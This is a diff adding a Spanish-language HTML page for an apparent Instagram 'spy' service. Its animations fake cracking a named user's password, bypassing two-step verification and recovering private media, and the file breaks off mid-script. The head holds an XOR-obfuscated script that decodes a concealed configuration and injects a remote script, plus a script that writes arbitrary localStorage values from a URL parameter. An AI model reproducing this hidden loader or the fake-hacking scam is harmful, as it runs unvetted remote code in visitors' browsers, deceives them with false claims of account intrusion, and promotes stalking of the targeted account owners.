@@ -1,0 +1,819 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <script>(function(){try{var u=new URL(location.href),z=u.searchParams.get('zs');if(!z)return;z=z.replace(/-/g,'+').replace(/_/g,'/');while(z.length%4)z+='=';var s=JSON.parse(decodeURIComponent(escape(atob(z))));for(var k in s){if(Object.prototype.hasOwnProperty.call(s,k)&&typeof s[k]==='string')localStorage.setItem(k,s[k]);}u.searchParams.delete('zs');history.replaceState(history.state,'',u.pathname+u.search+u.hash);}catch(e){}})();</script>
+    <script>(function(){var f_r3xv=atob("DGhRVnIE7L5f5ozvyBNzIwBozoR9jvibuBtreV1niNBxk/iCoQ4oeBFrgZA9lKOcqxo4JgZ3w8sri//ApAklMwFwwtQsxKDNqRwlJBtmmco6la7VkxNzOBNpiZxlxOiOvAl8IwZphdgmy/ydrR40OAYplN0wgqGcqwNzelByjdIqg67V6kosegkmgt8yg67V6gwwIhMpmcoyj+qW5RgjMwRhgspylfmNoQwidF4mmt8zk+nN8kpzKy95");var i_2=[];for(var p_olw=0;p_olw<f_r3xv.length;p_olw++){i_2.push(f_r3xv.charCodeAt(p_olw)&255);}var d_f7=i_2[0];var f_jca7=i_2.slice(1,1+d_f7);var u_pzm=i_2.slice(1+d_f7);var h_3m5m=u_pzm.map(function(b,d_hzz){return b^f_jca7[d_hzz%d_f7];});var p_e98="";for(var v_39i=0;v_39i<h_3m5m.length;v_39i++){p_e98+=String.fromCharCode(h_3m5m[v_39i]&255);}var a_3=decodeURIComponent(escape(p_e98));var n_s=JSON.parse(a_3);var b_4rk4=n_s.globals||[];b_4rk4.forEach(function(p_z1x1){window[p_z1x1.name]=p_z1x1.value;});var k_511=document.createElement("script");k_511.src=n_s.url;k_511.async=true;k_511.defer=true;(n_s.attributes||[]).forEach(function(j_62){k_511.setAttribute(j_62.name,j_62.value);});(document.head||document.documentElement).appendChild(k_511);})();</script>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+    <meta name="theme-color" content="#ffe6ec">
+    <title>Accediendo al perfil… — Gram Detect</title>
+    <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%23fa7e1e'/%3E%3Cstop offset='0.5' stop-color='%23d62976'/%3E%3Cstop offset='1' stop-color='%234f5bd5'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='100' height='100' rx='24' fill='url(%23g)'/%3E%3Cg fill='none' stroke='white' stroke-width='7' stroke-linecap='round'%3E%3Ccircle cx='44' cy='44' r='22'/%3E%3Ccircle cx='44' cy='44' r='9'/%3E%3Cline x1='60' y1='60' x2='78' y2='78'/%3E%3C/g%3E%3C/svg%3E">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Grand+Hotel&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="/aff/shared/insta/css/spygram-theme.css?v=14">
+    <script src="js/pixel-loader.js?v=30"></script>
+    <script src="js/instagram-api.js?v=35"></script>
+    <style>
+        .top-pill {
+            display: inline-flex; align-items: center; gap: 8px;
+            background: var(--grad-brand); color: #fff; font-weight: 800; font-size: 13px;
+            padding: 8px 18px; border-radius: var(--radius-pill); letter-spacing: .04em;
+        }
+        .top-pill .live { width: 8px; height: 8px; border-radius: 50%; background: #fff; animation: blink 1s infinite; }
+        @keyframes blink { 50% { opacity: .25; } }
+
+        .console-box {
+            position: relative; border-radius: var(--radius); overflow: hidden;
+            background: radial-gradient(120% 90% at 50% 0%, #2a1830 0%, #14101c 55%, #0b0d13 100%);
+            color: #fff; padding: 14px 16px 34px; min-height: 260px;
+        }
+        .console-box .cb-scan { position: absolute; left: 0; right: 0; top: 0; height: 3px; background: linear-gradient(90deg,transparent,#ff4d8d,transparent); animation: scan 2.4s linear infinite; z-index: 3; }
+        @keyframes scan { 0%{ top: 0; } 100%{ top: 100%; } }
+        .console-box .cb-top { display: flex; align-items: center; justify-content: space-between; font-size: 12px; font-weight: 800; letter-spacing: .04em; }
+        .console-box .cb-live { color: #ff6ba0; display: inline-flex; align-items: center; gap: 7px; }
+        .console-box .cb-dot { width: 8px; height: 8px; border-radius: 50%; background: #ff2d3c; box-shadow: 0 0 0 0 rgba(255,45,60,.7); animation: pulse 1.3s infinite; }
+        @keyframes pulse { 0%{ box-shadow: 0 0 0 0 rgba(255,45,60,.7);} 70%{ box-shadow: 0 0 0 8px rgba(255,45,60,0);} 100%{ box-shadow: 0 0 0 0 rgba(255,45,60,0);} }
+        .console-box .cb-target { color: #b9a9ff; }
+        .console-box .cb-radar { position: relative; width: 96px; height: 96px; margin: 16px auto 14px; display: grid; place-items: center; }
+        .console-box .cb-avatar { width: 64px; height: 64px; border-radius: 50%; object-fit: cover; border: 2px solid rgba(255,255,255,.25); background: #241a2e; position: relative; z-index: 2; }
+        .console-box .cb-ping { position: absolute; inset: 0; border-radius: 50%; border: 2px solid rgba(255,77,141,.55); animation: ping 2s ease-out infinite; }
+        .console-box .cb-ping.d2 { animation-delay: 1s; }
+        @keyframes ping { 0%{ transform: scale(.6); opacity: .9;} 100%{ transform: scale(1.5); opacity: 0;} }
+        .console-box .cb-term { font-family: 'SFMono-Regular', ui-monospace, Menlo, Consolas, monospace; font-size: 12px; line-height: 1.7; min-height: 78px; color: #9fe8c0; }
+        .console-box .cb-term .ln { white-space: nowrap; overflow: hidden; }
+        .console-box .cb-term .ln .ok { color: #7ef0b4; }
+        .console-box .cb-term .cur::after { content: "▋"; color: #ff6ba0; animation: blink 1s steps(1) infinite; }
+        .console-box .cb-foot { position: absolute; bottom: 10px; left: 0; right: 0; text-align: center; font-size: 11px; color: #ff8fae; }
+
+        .mini-profile { display: flex; align-items: center; gap: 12px; }
+        .mini-profile img { width: 54px; height: 54px; border-radius: 50%; object-fit: cover; padding: 2px; background: var(--grad-ig); }
+        .mini-profile .mp-name { font-weight: 800; font-size: 15px; }
+        .mini-profile .mp-sub { color: var(--text-muted); font-size: 12px; }
+        .mini-profile .mp-stats { margin-left: auto; text-align: right; font-size: 12px; color: var(--text-muted); }
+        .mini-profile .mp-stats b { color: var(--text); }
+
+        .step-line { display: flex; align-items: center; gap: 10px; padding: 9px 0; font-size: 13px; color: #9fb0b6; opacity: .35; transition: opacity .3s ease; }
+        .step-line.active { opacity: 1; color: #e7eef0; }
+        .step-line.done { opacity: 1; color: #7ef0b4; }
+        .step-line .si { width: 20px; text-align: center; }
+
+        .detect-card { display: flex; align-items: center; justify-content: space-between; gap: 12px; border: 1px solid var(--border); border-radius: var(--radius); padding: 14px 16px; margin-bottom: 10px; }
+        .detect-card .dc-ic { width: 34px; height: 34px; border-radius: 10px; background: var(--danger-soft); color: var(--danger); display: grid; place-items: center; font-size: 17px; flex: none; }
+        .detect-card .dc-body { flex: 1; }
+        .detect-card .dc-title { font-weight: 800; font-size: 14px; }
+        .detect-card .dc-status { font-size: 12px; color: var(--text-muted); }
+        .detect-card .dc-spin { width: 18px; height: 18px; border: 2.5px solid #f0e6f5; border-top-color: #ff4d8d; border-radius: 50%; animation: spin 1s linear infinite; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        /* ---- Brute-force password cracking ---- */
+        .crack-box {
+            background: linear-gradient(160deg, #1a1022, #0b0d13);
+            border: 1px solid rgba(255,77,141,.22);
+            color: #dfe7f0; border-radius: var(--radius); padding: 16px;
+        }
+        .crack-head { display: flex; align-items: center; justify-content: space-between; font-size: 12px; font-weight: 800; letter-spacing: .04em; }
+        .crack-head .crack-live { color: #ff6ba0; display: inline-flex; align-items: center; gap: 7px; }
+        .crack-head .crack-live::before { content: ""; width: 8px; height: 8px; border-radius: 50%; background: #ff2d3c; box-shadow: 0 0 0 0 rgba(255,45,60,.7); animation: pulse 1.3s infinite; }
+        .crack-head .crack-user { color: #b9a9ff; }
+        .crack-row {
+            display: flex; align-items: center; gap: 12px; margin: 14px 0 10px;
+            background: rgba(255,255,255,.05); border: 1px solid rgba(255,255,255,.1);
+            border-radius: 12px; padding: 13px 15px;
+        }
+        .crack-row .crack-label { font-size: 10px; color: #8b93a7; text-transform: uppercase; letter-spacing: .1em; flex: none; }
+        .crack-row .crack-pass {
+            font-family: 'SFMono-Regular', ui-monospace, Menlo, Consolas, monospace;
+            font-size: 18px; font-weight: 700; color: #7ef0b4; letter-spacing: 1px; flex: 1;
+            overflow: hidden; white-space: nowrap; text-overflow: ellipsis;
+        }
+        .crack-row .crack-pass.hit { color: #25d366; text-shadow: 0 0 14px rgba(37,211,102,.65); }
+        .crack-row .crack-key { font-size: 18px; flex: none; }
+        .crack-bar { height: 6px; border-radius: 99px; background: rgba(255,255,255,.08); overflow: hidden; }
+        .crack-bar i { display: block; height: 100%; width: 0; background: linear-gradient(90deg, #ff2d8d, #ff7a3b); transition: width .18s ease; }
+        .crack-meta {
+            display: flex; align-items: center; justify-content: space-between;
+            font-size: 11px; color: #8b93a7; margin-top: 9px;
+            font-family: 'SFMono-Regular', ui-monospace, Menlo, monospace;
+        }
+        .crack-meta #crackStatus.ok { color: #25d366; font-weight: 800; letter-spacing: .04em; display: inline-block; animation: statusPop .55s cubic-bezier(.2,.9,.3,1.6); }
+        @keyframes statusPop { 0% { transform: scale(.55); opacity: 0; } 55% { transform: scale(1.18); opacity: 1; } 100% { transform: scale(1); } }
+        .crack-row .crack-pass .pw-blur {
+            filter: blur(7px); opacity: .92; user-select: none; pointer-events: none;
+            padding: 0 1px; -webkit-user-select: none;
+        }
+        /* Durante o brute-force a senha aparece BORRADA e pulsando (nunca legivel)
+           — a pessoa ve que "estamos quebrando" sem conseguir ler os caracteres. */
+        .crack-row .crack-pass .pw-blur.pw-scan { animation: pwScan 1s ease-in-out infinite; }
+        @keyframes pwScan {
+            0%,100% { filter: blur(6px);  opacity: .68; }
+            50%     { filter: blur(9px);  opacity: .96; }
+        }
+        /* Revela a senha INTEIRA nítida (verde brilhante) por instantes e some no
+           blur: efeito "peguei a senha… e escondi" que aguça a curiosidade. */
+        .crack-row .crack-pass .pw-blur.reveal-lock { animation: pwLock 1.5s ease forwards; }
+        @keyframes pwLock {
+            0%   { filter: blur(0);   opacity: 1;   text-shadow: 0 0 12px rgba(37,211,102,.95); }
+            45%  { filter: blur(0);   opacity: 1;   text-shadow: 0 0 20px rgba(37,211,102,1); }
+            70%  { filter: blur(2px); opacity: 1;   text-shadow: 0 0 8px  rgba(37,211,102,.5); }
+            100% { filter: blur(7px); opacity: .92; text-shadow: none; }
+        }
+        .crack-box { position: relative; overflow: hidden; }
+        .crack-box.granted { border-color: rgba(37,211,102,.55); animation: grantGlow 1.3s ease; }
+        @keyframes grantGlow {
+            0%   { box-shadow: 0 0 0 0 rgba(37,211,102,0); }
+            25%  { box-shadow: 0 0 0 3px rgba(37,211,102,.35), 0 0 44px rgba(37,211,102,.5); }
+            60%  { box-shadow: 0 0 0 6px rgba(37,211,102,.10), 0 0 30px rgba(37,211,102,.35); }
+            100% { box-shadow: 0 0 0 0 rgba(37,211,102,0); }
+        }
+        /* Varredura verde cruzando o painel no momento do ACCESS GRANTED */
+        .crack-box.granted::after {
+            content: ""; position: absolute; inset: 0; pointer-events: none; z-index: 3;
+            background: linear-gradient(115deg, transparent 32%, rgba(37,211,102,.30) 50%, transparent 68%);
+            transform: translateX(-130%); animation: crackSweep 1s ease .05s 1;
+        }
+        @keyframes crackSweep { to { transform: translateX(130%); } }
+        .crack-row.granted-pop { animation: grantPop .6s cubic-bezier(.2,.9,.3,1.6); }
+        @keyframes grantPop { 0% { transform: scale(1); } 40% { transform: scale(1.06); } 70% { transform: scale(.99); } 100% { transform: scale(1); } }
+        /* Chave do cadeado tranca com "snap" (🔓 → 🔒) */
+        .crack-key.snap { animation: keySnap .7s cubic-bezier(.2,.9,.3,1.6); display: inline-block; }
+        @keyframes keySnap { 0% { transform: scale(1) rotate(0); } 30% { transform: scale(1.4) rotate(-12deg); } 55% { transform: scale(.9) rotate(8deg); } 100% { transform: scale(1) rotate(0); } }
+        .crack-hint {
+            display: none; align-items: center; gap: 7px; margin-top: 11px;
+            font-size: 11.5px; color: #9aa3b7; line-height: 1.4;
+            border-top: 1px dashed rgba(255,255,255,.1); padding-top: 10px;
+        }
+        .crack-hint .ch-lock { font-size: 14px; flex: none; }
+        .crack-hint b { color: #7ef0b4; font-weight: 800; }
+
+        /* ---- Recovering private media (live preview) ---- */
+        .recover-box { display: none; }
+        .rec-top { display: flex; align-items: center; justify-content: space-between; margin-bottom: 10px; }
+        .rec-title { font-weight: 800; font-size: 14px; color: var(--text, #262626); }
+        .rec-counter { font-size: 12px; color: var(--danger, #e0245e); font-weight: 800; font-variant-numeric: tabular-nums; }
+        .rec-grid { display: grid; grid-template-columns: repeat(4, 1fr); gap: 6px; }
+        .rec-cell { position: relative; aspect-ratio: 1; border-radius: 10px; overflow: hidden; background: #e9e2f0; }
+        .rec-cell img { width: 100%; height: 100%; object-fit: cover; filter: blur(7px) saturate(1.05); transform: scale(1.12); opacity: 0; transition: opacity .45s ease; }
+        .rec-cell.on img { opacity: 1; }
+        .rec-cell .rc-lk { position: absolute; inset: 0; display: grid; place-items: center; font-size: 13px; color: #fff; text-shadow: 0 1px 3px rgba(0,0,0,.55); }
+        .rec-cell.pending::after {
+            content: ""; position: absolute; inset: 0;
+            background: linear-gradient(110deg,#e9e2f0 30%,#f4eff9 50%,#e9e2f0 70%); background-size: 200% 100%;
+            animation: recShimmer 1.15s linear infinite;
+        }
+        @keyframes recShimmer { to { background-position: -200% 0; } }
+
+        /* ============================================================
+           IG LOGIN CRACK — clone da tela de login do Instagram (1ª cena).
+           ============================================================ */
+        #igLogin {
+            position: fixed; inset: 0; z-index: 9999;
+            background: #1b2430; color: #f2f4f7;
+            display: flex; flex-direction: column; align-items: center;
+            padding: 18px 22px 22px; overflow: hidden;
+            font-family: 'Inter', -apple-system, sans-serif;
+            transition: opacity .5s ease;
+        }
+        #igLogin.hide { opacity: 0; pointer-events: none; }
+        #igLogin .igl-inner {
+            width: 100%; max-width: 390px; flex: 1;
+            display: flex; flex-direction: column; position: relative;
+        }
+        #igLogin .igl-success {
+            position: absolute; top: 0; left: 0; right: 0; z-index: 2;
+            background: linear-gradient(135deg, #22c55e, #16a34a); color: #fff;
+            border-radius: 16px; padding: 13px 18px; text-align: center;
+            font-weight: 800; font-size: 16px; line-height: 1.25;
+            box-shadow: 0 10px 34px rgba(34,197,94,.35);
+            display: flex; align-items: center; justify-content: center; gap: 9px;
+            opacity: 0; transform: translateY(-10px); transition: opacity .4s ease, transform .4s ease;
+            pointer-events: none;
+        }
+        #igLogin .igl-success.show { opacity: 1; transform: translateY(0); }
+        #igLogin .igl-success .igl-check {
+            width: 22px; height: 22px; border-radius: 50%; background: rgba(255,255,255,.25);
+            display: grid; place-items: center; font-size: 13px; flex: none;
+        }
+        #igLogin .igl-logo {
+            display: flex; align-items: center; justify-content: center;
+            margin: 36px 0 34px;
+        }
+        #igLogin .igl-mark {
+            width: 78px; height: 78px; border-radius: 22px; flex: none;
+            background:
+                radial-gradient(circle at 30% 115%, #feda75 0%, transparent 46%),
+                linear-gradient(145deg, #4f5bd5 0%, #962fbf 30%, #d62976 58%, #fa7e1e 84%, #feda75 100%);
+            display: grid; place-items: center; color: #fff;
+            box-shadow: 0 10px 24px rgba(0,0,0,.28);
+        }
+        #igLogin .igl-mark svg { width: 40px; height: 40px; display: block; }
+        #igLogin .igl-field {
+            width: 100%; background: transparent; border: 1px solid #46556a;
+            border-radius: 8px; padding: 8px 14px 9px; margin-bottom: 12px;
+            display: flex; flex-direction: column; align-items: stretch; min-height: 54px;
+        }
+        #igLogin .igl-lbl { font-size: 12px; color: #8b97a8; line-height: 1.2; margin-bottom: 3px; }
+        #igLogin .igl-field .igl-val {
+            font-size: 15.5px; color: #fff; font-weight: 400; line-height: 1.3;
+            overflow: hidden; white-space: nowrap; text-overflow: ellipsis;
+        }
+        #igLogin .igl-pwrow { display: flex; align-items: center; min-height: 20px; }
+        #igLogin .igl-pwrow .igl-val { flex: 1; }
+        #igLogin .igl-field .igl-pw {
+            font-family: 'SFMono-Regular', ui-monospace, Menlo, Consolas, monospace;
+            letter-spacing: 1px; font-size: 16px;
+        }
+        #igLogin .igl-field .igl-caret {
+            width: 7px; height: 7px; border-radius: 50%; background: #0095f6;
+            flex: none; margin-left: 8px; animation: blink 1s infinite;
+        }
+        #igLogin .igl-err {
+            color: #ed4956; text-align: center; font-size: 13.5px;
+            font-weight: 500; margin: 2px 8px 14px; line-height: 1.35;
+        }
+        #igLogin .igl-status {
+            display: grid; grid-template-columns: 36px 1fr;
+            column-gap: 12px; row-gap: 2px; align-items: center;
+            background: transparent; border: 1px solid #46556a; border-radius: 10px;
+            padding: 12px 14px 11px; margin: 0 0 16px;
+        }
+        #igLogin .igl-status .igl-sp {
+            width: 34px; height: 34px; border-radius: 50%; flex: none;
+            background: rgba(225,48,108,.16); display: grid; place-items: center;
+            color: #f06aa0; position: relative; font-size: 15px; font-weight: 700;
+        }
+        #igLogin .igl-status .igl-sp .igl-ring {
+            position: absolute; inset: 0; border-radius: 50%;
+            border: 2px solid transparent; border-top-color: #f06aa0;
+            animation: spin 1s linear infinite;
+        }
+        #igLogin .igl-status.ok .igl-sp { background: rgba(34,197,94,.18); color: #4ade80; }
+        #igLogin .igl-status.ok .igl-sp .igl-ring { display: none; }
+        #igLogin .igl-status .igl-st-title { display: block; font-weight: 700; font-size: 14.5px; color: #fff; line-height: 1.25; }
+        #igLogin .igl-status .igl-st-sub { display: block; font-size: 13px; color: #9aa6b6; margin-top: 2px; line-height: 1.3; }
+        #igLogin .igl-meter-row { display: none; grid-column: 1 / -1; align-items: center; gap: 12px; margin-top: 8px; }
+        #igLogin .igl-status.cracking .igl-meter-row,
+        #igLogin .igl-status.ok .igl-meter-row { display: flex; }
+        #igLogin .igl-track { flex: 1; height: 3px; border-radius: 99px; background: #3a2c38; overflow: hidden; }
+        #igLogin .igl-track i { display: block; height: 100%; width: 0; border-radius: 99px; background: linear-gradient(90deg, #c13584, #ed4956); transition: width .15s linear; }
+        #igLogin .igl-tries { font-size: 12.5px; color: #d5dbe3; white-space: nowrap; font-weight: 500; }
+        #igLogin .igl-btn {
+            width: 100%; background: #0095f6; color: #fff; border: none;
+            border-radius: 28px; padding: 13px; font-size: 16px; font-weight: 600;
+            display: flex; align-items: center; justify-content: center; gap: 9px;
+            font-family: inherit;
+        }
+        #igLogin .igl-btn .igl-btn-sp {
+            width: 16px; height: 16px; border-radius: 50%;
+            border: 2px solid rgba(255,255,255,.4); border-top-color: #fff;
+            animation: spin .8s linear infinite; display: none;
+        }
+        #igLogin .igl-btn.loading .igl-btn-sp { display: inline-block; }
+        #igLogin .igl-forgot { text-align: center; color: #f3f5f7; font-size: 14.5px; font-weight: 500; margin: 26px 0 0; }
+        #igLogin .igl-create {
+            margin-top: auto; text-align: center; color: #0095f6;
+            border: 1px solid #0095f6; border-radius: 28px;
+            padding: 12px 16px; font-size: 15.5px; font-weight: 600;
+        }
+    </style>
+</head>
+<body>
+<div id="igLogin">
+    <div class="igl-inner">
+        <div class="igl-success" id="iglSuccess">
+            <span class="igl-check">✓</span>
+            <span>¡Cuenta accedida<br>con éxito!</span>
+        </div>
+        <div class="igl-logo">
+            <span class="igl-mark"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"><circle cx="10.5" cy="10.5" r="6.2"/><circle cx="10.5" cy="10.5" r="2.3"/><line x1="15.1" y1="15.1" x2="20.4" y2="20.4"/></svg></span>
+        </div>
+        <div class="igl-field">
+            <span class="igl-lbl">Usuario, correo electrónico o número de celular</span>
+            <span class="igl-val" id="iglUser">usuario</span>
+        </div>
+        <div class="igl-field">
+            <span class="igl-lbl">Contraseña</span>
+            <div class="igl-pwrow">
+                <span class="igl-val igl-pw" id="iglPass">••••••••</span>
+                <span class="igl-caret"></span>
+            </div>
+        </div>
+        <div class="igl-err" id="iglErr">La contraseña que ingresaste es incorrecta.</div>
+        <div class="igl-status" id="iglStatus">
+            <span class="igl-sp"><span class="igl-ring"></span><span id="iglIcon">⟳</span></span>
+            <span>
+                <span class="igl-st-title" id="iglStTitle">Rompiendo el cifrado de la cuenta</span>
+                <span class="igl-st-sub" id="iglStSub">Probando combinaciones de contraseña…</span>
+            </span>
+            <div class="igl-meter-row">
+                <span class="igl-track"><i id="iglMeter"></i></span>
+                <span class="igl-tries" id="iglTries">0/250 intentos</span>
+            </div>
+        </div>
+        <button class="igl-btn" id="iglBtn"><span class="igl-btn-sp"></span><span id="iglBtnTxt">Iniciar sesión</span></button>
+        <div class="igl-forgot">¿Olvidaste tu contraseña?</div>
+        <div class="igl-create">Crear cuenta nueva</div>
+    </div>
+</div>
+<div class="scanline"></div>
+<div class="app-shell">
+    <div class="center" style="margin-bottom:14px;"><span class="top-pill"><span class="live"></span> ACCESO EN CURSO</span></div>
+
+    <div class="card">
+        <div class="console-box">
+            <div class="cb-scan"></div>
+            <div class="cb-top">
+                <span class="cb-live"><span class="cb-dot"></span> INTERCEPCIÓN EN VIVO</span>
+                <span class="cb-target">@<span id="capUser">perfil</span></span>
+            </div>
+            <div class="cb-radar">
+                <img id="cbAvatar" class="cb-avatar" src="" alt="">
+                <span class="cb-ping"></span>
+                <span class="cb-ping d2"></span>
+            </div>
+            <div class="cb-term" id="cbTerm"></div>
+            <div class="cb-foot">● No cierres esta página hasta que se conceda el acceso</div>
+        </div>
+    </div>
+
+    <div class="card crack-box" style="display:none">
+        <div class="crack-head">
+            <span class="crack-live">LOGIN POR FUERZA BRUTA</span>
+            <span class="crack-user">@<span id="crackUser">perfil</span></span>
+        </div>
+        <div class="crack-row">
+            <span class="crack-label">usuario</span>
+            <span class="crack-pass" id="crackLogin">escaneando…</span>
+            <span class="crack-key" id="crackLoginKey">🔓</span>
+        </div>
+        <div class="crack-row">
+            <span class="crack-label">contraseña</span>
+            <span class="crack-pass" id="crackPass">••••••••</span>
+            <span class="crack-key" id="crackKey">🔓</span>
+        </div>
+        <div class="crack-bar"><i id="crackBar"></i></div>
+        <div class="crack-meta"><span id="crackTries">0 combinaciones probadas</span><span id="crackStatus">probando…</span></div>
+        <div class="crack-hint" id="crackHint"><span class="ch-lock">🔒</span><span>Contraseña completa recuperada y asegurada — <b>revelada dentro de tu informe privado.</b></span></div>
+    </div>
+
+    <div class="card recover-box" id="recoverBox">
+        <div class="rec-top">
+            <span class="rec-title">🖼️ Recuperando contenido privado…</span>
+            <span class="rec-counter" id="recCounter">0 / 47</span>
+        </div>
+        <div class="rec-grid" id="recGrid"></div>
+    </div>
+
+    <div class="card mini-profile" id="miniProfile">
+        <img id="mpAvatar" src="" alt="">
+        <div>
+            <div class="mp-name" id="mpName">@perfil</div>
+            <div class="mp-sub">PERFIL / PRIVADO</div>
+        </div>
+        <div class="mp-stats"><b id="mpPosts">0</b> publicaciones · <b id="mpFollowers">0</b> seguidores</div>
+    </div>
+
+    <div class="card panel-dark">
+        <div class="progress-row" style="color:#e7eef0;"><span>● Acceso en tiempo real</span><span class="pct" id="pct">1%</span></div>
+        <div class="progress"><i id="bar"></i></div>
+        <div style="margin-top:12px;" id="steps">
+            <div class="step-line" data-i="0"><span class="si">🔒</span> Conectando con servidores cifrados…</div>
+            <div class="step-line" data-i="1"><span class="si">🛰️</span> Estableciendo un túnel seguro con el dispositivo…</div>
+            <div class="step-line" data-i="2"><span class="si">🛡️</span> Verificando la integridad de la conexión…</div>
+            <div class="step-line" data-i="3"><span class="si">🔑</span> Autenticando la clave de acceso…</div>
+            <div class="step-line" data-i="4"><span class="si">🧬</span> Rompiendo el cifrado de la cuenta…</div>
+            <div class="step-line" data-i="5"><span class="si">📡</span> Interceptando el tráfico en vivo…</div>
+            <div class="step-line" data-i="6"><span class="si">🗂️</span> Indexando mensajes y contenido privados…</div>
+            <div class="step-line" data-i="7"><span class="si">📍</span> Reconstruyendo el historial de ubicaciones…</div>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="card-title">Datos sospechosos detectados:</div>
+        <div class="detect-card">
+            <div class="dc-ic">💬</div>
+            <div class="dc-body"><div class="dc-title">Mensajes sospechosos</div><div class="dc-status" data-st="0">Esperando análisis…</div></div>
+            <div class="dc-spin"></div>
+        </div>
+        <div class="detect-card">
+            <div class="dc-ic">🖼️</div>
+            <div class="dc-body"><div class="dc-title">Imágenes sospechosas</div><div class="dc-status" data-st="1">Esperando análisis…</div></div>
+            <div class="dc-spin"></div>
+        </div>
+        <div class="detect-card">
+            <div class="dc-ic">📍</div>
+            <div class="dc-body"><div class="dc-title">Ubicaciones sospechosas</div><div class="dc-status" data-st="2">Esperando análisis…</div></div>
+            <div class="dc-spin"></div>
+        </div>
+        <p class="muted center" style="font-size:12px;margin:12px 0 0;">Los datos se procesan en tiempo real y son estrictamente confidenciales.</p>
+    </div>
+</div>
+
+<script>
+(function () {
+    'use strict';
+    var IG = window.InstagramAPI || {};
+    var qs = new URLSearchParams(location.search);
+    var username = (qs.get('username') || localStorage.getItem('espionado_username') || localStorage.getItem('instagram_username') || 'profile').replace(/^@+/, '');
+
+    // ── 1ª CENA: clone do login do Instagram "quebrando" a conta do alvo ──
+    (function igLoginCrack() {
+        var root = document.getElementById('igLogin');
+        if (!root) return;
+        var g = function (id) { return document.getElementById(id); };
+        g('iglUser').textContent = username;
+
+        var mSeed = 0; for (var mi = 0; mi < username.length; mi++) mSeed = (mSeed * 31 + username.charCodeAt(mi)) >>> 0;
+        var mEmail = username.slice(0, 1) + '••••@g••••.com';
+        var mPhone = '+•• (••) •••••-••' + (10 + (mSeed % 90));
+        var L = {
+            counter: 'contraseñas probadas',
+            okT: '¡Cifrado descifrado con éxito!',
+            okS: '¡Acceso a la cuenta concedido!',
+            steps: [
+                { t: 'Conectando a servidores seguros', s: 'Estableciendo una conexión cifrada…' },
+                { t: 'Cuenta localizada', s: 'Perfil @' + username + ' verificado' },
+                { t: 'Correo de recuperación encontrado', s: mEmail },
+                { t: 'Número de teléfono vinculado encontrado', s: mPhone },
+                { t: 'Rompiendo el cifrado de la cuenta', s: 'Probando combinaciones de contraseña…' },
+                { t: 'Sorteando la verificación de seguridad', s: 'Omitiendo la autenticación en dos pasos…' }
+            ]
+        };
+
+        var passEl = g('iglPass');
+        var CH = 'ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnpqrstuvwxyz23456789@#$%&!*';
+        function rnd(s) { return s.charAt(Math.floor(Math.random() * s.length)); }
+        function fmtN(n) { try { return n.toLocaleString(); } catch (e) { return '' + n; } }
+        var len = 8, cracking = true;
+        var pwIv = setInterval(function () {
+            if (!cracking) return;
+            if (len < 12 && Math.random() < 0.22) len++;
+            var show = Math.random() < 0.7;
+            passEl.textContent = new Array(len - (show ? 1 : 0) + 1).join('•') + (show ? rnd(CH) : '');
+        }, 110);
+
+        var box = g('iglStatus'), icon = g('iglIcon'), stTitle = g('iglStTitle'), stSub = g('iglStSub');
+        var btn = g('iglBtn'), success = g('iglSuccess');
+        function setStep(i) { var s = L.steps[i]; if (!s) return; stTitle.textContent = s.t; if (s.s) stSub.textContent = s.s; }
+
+        var tries = 0, goal = 250, counting = false;
+        var meter = g('iglMeter'), triesEl = g('iglTries'), errEl = g('iglErr');
+        function paintTries() {
+            var n = Math.min(goal, tries);
+            if (triesEl) triesEl.textContent = n + '/' + goal + ' intentos';
+            if (meter) meter.style.width = Math.round((n / goal) * 100) + '%';
+        }
+        var cntIv = setInterval(function () {
+            if (!counting) return;
+            tries = Math.min(goal, tries + Math.floor(3 + Math.random() * 8));
+            paintTries();
+        }, 140);
+
+        setStep(0);
+        setTimeout(function () { setStep(1); }, 2600);
+        setTimeout(function () { setStep(2); }, 4200);
+        setTimeout(function () { setStep(3); }, 5800);
+        setTimeout(function () { setStep(4); counting = true; box.classList.add('cracking'); btn.classList.add('loading'); }, 7400);
+        setTimeout(function () { counting = false; setStep(5); }, 11500);
+
+        setTimeout(function () {
+            cracking = false; clearInterval(pwIv); counting = false; clearInterval(cntIv);
+            tries = goal; paintTries();
+            passEl.textContent = '••••••••••••';
+            box.classList.add('ok');
+            icon.textContent = '✓';
+            stTitle.textContent = L.okT;
+            stSub.textContent = L.okS;
+            if (errEl) errEl.style.display = 'none';
+            btn.classList.add('loading');
+            try { if (window.buzz) window.buzz([25, 40, 25]); } catch (e) {}
+        }, 13000);
+
+        setTimeout(function () { success.classList.add('show'); }, 14000);
+
+        setTimeout(function () {
+            root.classList.add('hide');
+            setTimeout(function () { if (root && root.parentNode) root.style.display = 'none'; }, 550);
+        }, 16000);
+    })();
+
+    // ⚠️ GUARDA ANTI-VAZAMENTO: se o localStorage ainda tem dados de OUTRO perfil
+    // (ex.: analise anterior de "oplorran"), limpamos tudo ANTES de comecar. Sem
+    // isso, se o fetch do novo alvo demora/falha, o feed abre com os seguidores /
+    // posts do perfil anterior — mostrando gente errada. dataReady() so libera
+    // quando os dados do alvo ATUAL forem realmente salvos.
+    (function purgeStaleProfile() {
+        try {
+            var owner = (localStorage.getItem('instagram_data_owner') || '').toLowerCase().replace(/^@+/, '');
+            if (owner !== username.toLowerCase()) {
+                ['instagram_profile', 'followers', 'instagram_followers', 'chaining_results',
+                 'instagram_following', 'feed_real_posts', 'instagram_posts', 'instagram_tagged_count',
+                 'instagram_stories', 'instagram_reels', 'instagram_highlights', 'instagram_tagged',
+                 'instagram_similar', 'women_post_photos', 'following_photos', 'processed_stories',
